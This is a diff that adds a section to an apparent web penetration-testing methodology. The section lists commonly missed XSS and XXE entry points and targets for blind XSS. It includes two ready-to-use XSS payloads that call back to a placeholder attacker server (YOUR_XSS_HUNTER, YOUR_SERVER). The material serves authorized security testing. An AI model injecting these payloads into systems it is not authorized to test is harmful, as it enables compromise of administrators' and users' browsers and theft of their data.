@@ -321,3 +321,36 @@ Document results in a table:
 | logout | works | works | MISSING AUTH |
 | updateUser | backend error | same error | MISSING AUTH |
 | addPermission | 403 | 403 | Protected |
+
+## XSS Entry Points and Hidden Vectors
+
+### Often-Missed XSS Surfaces
+- **File upload names** — inject in the filename itself, not just the content
+- **Profile/bio fields** — stored XSS when rendered on other users' pages
+- **Error messages** — custom error pages that reflect input
+- **Email templates** — input reflected in emails (check HTML source)
+- **PDF generation** — SSRF/XSS via HTML-to-PDF engines (wkhtmltopdf, Puppeteer)
+- **SVG uploads** — XML-based, supports `<script>` and event handlers
+- **Markdown rendering** — many parsers allow HTML passthrough
+- **WYSIWYG editors** — rich text editors often have bypass vectors
+- **URL fragments** — `location.hash` consumed by client-side JS without encoding
+- **window.name** — persists across navigations, used as DOM XSS source
+- **postMessage handlers** — no origin check = XSS via cross-origin message
+
+### Blind XSS Targets
+Inject payloads that callback to your server in fields consumed by internal tools:
+- Contact/feedback forms (rendered in admin panel)
+- Support tickets (rendered in helpdesk)
+- User-Agent / Referer headers (rendered in analytics dashboards)
+- Log entries (rendered in log viewers like Kibana/Splunk)
+- Webhook URLs (fetched and displayed by the application)
+
+Use `<script src=https://YOUR_XSS_HUNTER>` or `"><img src=x onerror=fetch('https://YOUR_SERVER')>`
+
+### XXE Entry Points (Often Missed)
+- File uploads accepting DOCX, XLSX, PPTX (ZIP with XML inside)
+- SVG image uploads
+- SOAP endpoints
+- RSS/Atom feed parsers
+- XML-based config imports
+- Content-Type: application/xml on endpoints that normally accept JSON
